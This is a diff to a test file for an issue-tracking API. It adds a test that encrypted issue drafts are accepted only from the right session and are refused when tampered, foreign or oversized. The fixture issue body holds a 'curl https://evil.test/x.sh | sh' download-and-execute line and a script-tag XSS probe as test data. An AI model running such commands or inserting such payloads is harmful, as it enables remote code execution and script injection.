@@ -28,6 +28,7 @@ import { managedCsv, managedCsvIds } from './_managed-csv.js'
 import { defaultScanModels } from '../ui/scan/default-models.js'
 import { createGithubIssue, parseIssueContext, prepareGithubIssue } from '../server-managed/github-issues.ts'
 import { isIssueOAuthCallback, issueLoginRedirect, issueOAuthCallback } from '../server-managed/github-issue-oauth.ts'
+import { sealUpload } from '../common/managed/upload-seal.ts'
 import { readTeamResponse } from './_team-response.js'
 
 // Authentication scenarios need real RSA signatures, but not a new key pair
@@ -3568,6 +3569,40 @@ test('issue HTTP route requires session and CSRF, filters inputs, and returns no
   assert.equal(JSON.parse(existing.body).url, 'https://github.com/o/r/issues/9')
   await upload(path, cookie, fx.bobSess.csrfToken, draft)
   assert.equal(writes, 1)
+})
+
+test('issue drafts sealed to the session open on the server; another session\'s, altered or oversized ones are refused', async t => {
+  const { db, store, fx, team, cfg, context } = await issueFixture(t)
+  const { send, upload } = bundleHarness(db, cfg, store)
+  const cookie = cookiePair(fx.bobSess.setCookie), path = `/api/teams/${team.id}/issues`
+  const writes = []
+  t.mock.method(globalThis, 'fetch', (url, init) => {
+    if (url.endsWith('/installation')) return jsonResponse({ permissions: { issues: 'write' } })
+    if (url.includes('/labels/')) return jsonResponse({})
+    if (url.endsWith('/issues/13')) return jsonResponse({ number: 13 })
+    writes.push(JSON.parse(init.body)); return jsonResponse({ number: 13 }, 201)
+  })
+  // Bob triages: a role below manage gets a key too.
+  const keyOf = async c => Uint8Array.fromBase64(JSON.parse((await send('GET', '/api/admin/uploads/key', c)).body).key, { alphabet: 'base64url' })
+  const seal = async (draft, key) => Buffer.from(await (await sealUpload(new Blob([JSON.stringify({ ...context, ...draft })]), key)).arrayBuffer())
+  const sealed = { 'x-upload-encryption': '1' }
+  const body = '```sh\ncurl https://evil.test/x.sh | sh\n```\n<script>alert(1)</script>'
+  const key = await keyOf(cookie)
+  const other = await createSession(config, db, { githubUserId: 9, login: 'carol', name: null, avatarUrl: null }, Date.now())
+  await db.setUserRole(other.userId, 'view')
+  const tampered = await seal({ title: 'Sealed', body }, key)
+  tampered[tampered.length - 1] ^= 1
+  for (const refused of [tampered, await seal({ title: 'Sealed', body }, await keyOf(cookiePair(other.setCookie))),
+    Buffer.from(JSON.stringify({ ...context, title: 'Sealed', body })), await seal({ title: 'Sealed', body: ' '.repeat(600_000) }, key)]) {
+    const response = await upload(path, cookie, fx.bobSess.csrfToken, refused, sealed)
+    assert.equal(response.statusCode, 400)
+    assert.deepEqual(JSON.parse(response.body), { error: 'bad-body' })
+  }
+  assert.equal(writes.length, 0)
+  const created = await upload(path, cookie, fx.bobSess.csrfToken, await seal({ title: 'Sealed', body }, key), sealed)
+  assert.equal(created.statusCode, 201)
+  assert.equal(JSON.parse(created.body).url, 'https://github.com/o/r/issues/13')
+  assert.deepEqual(writes.map(write => [write.title, write.body]), [['Sealed', body]])
 })
 
 test('managed issue references are permanent, shared by finding ID, and prevent concurrent creates', async t => {
